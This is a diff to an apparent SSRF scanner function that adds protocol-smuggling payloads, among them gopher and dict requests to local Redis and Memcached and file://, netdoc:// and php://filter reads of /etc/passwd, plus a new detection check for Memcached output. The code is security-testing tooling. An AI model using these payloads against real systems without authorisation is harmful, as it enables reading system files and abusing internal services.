@@ -326,7 +326,14 @@ def test_protocol_smuggling(base_url: str, params: List[str], session: requests.
         "file:///etc/passwd",
         "file:///etc/hosts",
         "dict://localhost:6379/INFO",   # Redis
+        "dict://localhost:11211/stats",  # Memcached
+        "gopher://localhost:6379/_INFO",  # Redis via gopher
         "gopher://localhost:11211/_%0astats%0aquit",  # Memcached
+        "ldap://localhost:389/",
+        "tftp://localhost:69/",
+        "jar://http://127.0.0.1:8080/",
+        "php://filter/convert.base64-encode/resource=/etc/passwd",
+        "netdoc:///etc/passwd",
         "sftp://localhost:22",
     ]
     for proto in protocols:
@@ -341,9 +348,12 @@ def test_protocol_smuggling(base_url: str, params: List[str], session: requests.
                 if "root:" in body or "nobody:" in body:
                     finding("CRITICAL", f"SSRF file:// LFI via {param}",
                             test_url, proto, body[:300])
-                # Check for Redis info
+                # Check for Redis / Memcached control-plane output.
                 elif "redis_version" in body.lower():
                     finding("CRITICAL", f"SSRF dict:// Redis exposure via {param}",
+                            test_url, proto, body[:200])
+                elif "memcached" in body.lower() or body.lstrip().startswith("STAT "):
+                    finding("HIGH", f"SSRF dict:// Memcached exposure via {param}",
                             test_url, proto, body[:200])
             except Exception:
                 pass
